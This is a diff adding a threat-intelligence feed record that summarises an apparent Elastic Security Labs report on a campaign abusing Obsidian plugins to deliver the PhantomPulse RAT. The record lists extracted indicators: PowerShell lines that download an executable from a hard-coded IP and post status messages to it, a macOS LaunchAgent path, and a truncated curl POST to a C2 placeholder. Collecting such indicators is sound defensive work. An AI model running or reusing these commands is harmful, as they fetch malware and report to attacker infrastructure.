@@ -1,0 +1,69 @@
+{
+ "id": "2026-04-14-elastic-labs-phantom-in-the-vault-obsidian-abused-to-deliver-phantompulse",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Phantom in the vault: Obsidian abused to deliver PhantomPulse RAT",
+ "url": "https://www.elastic.co/security-labs/threat-command/phantom-in-the-vault",
+ "published": "2026-04-14",
+ "summary": "Elastic Security Labs uncovers a novel social engineering campaign that abuses the popular note-taking application, Obsidian's legitimate community plugin ecosystem. The campaign, which we track as REF6598, targets individuals in the financial and cryptocurrency sectors through elaborate social engineering on LinkedIn and Telegram.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "YARA",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "YARA",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Start-BitsTransfer -Source 'http://195.3.222.251/syncobs.exe?q=%23OBSIDIAN' `",
+   "section": "Stage 2"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-RestMethod -Uri \"http://195.3.222.251/stuk-phase\" -Method Post -Body @{ message = \"GLAUNCH SUCCESS\"; tag = $tag }",
+   "section": "Stage 2"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-RestMethod -Uri \"http://195.3.222.251/stuk-phase\" -Method Post -Body @{ message = \"RLAUNCH FAILED\"; tag = $tag }",
+   "section": "Stage 2"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Start-Sleep -Seconds 3",
+   "section": "Stage 2"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-RestMethod -Uri \"http://195.3.222.251/stuk-phase\" -Method Post -Body @{ message = \"GSESSION CLOSED\"; tag = $tag }",
+   "section": "Stage 2"
+  },
+  {
+   "kind": "file",
+   "platform": "macos",
+   "raw": "/Library/LaunchAgents/com.vfrfeufhtjpwgray.plist",
+   "section": "Stage 1: AppleScript via osascript"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -s --connect-timeout 5 --max-time 10 --retry 3 --retry-delay 2 -X POST <C2_URL> \\",
+   "program": "curl.exe",
+   "truncated": true,
+   "section": "Payload retrieval"
+  }
+ ]
+}
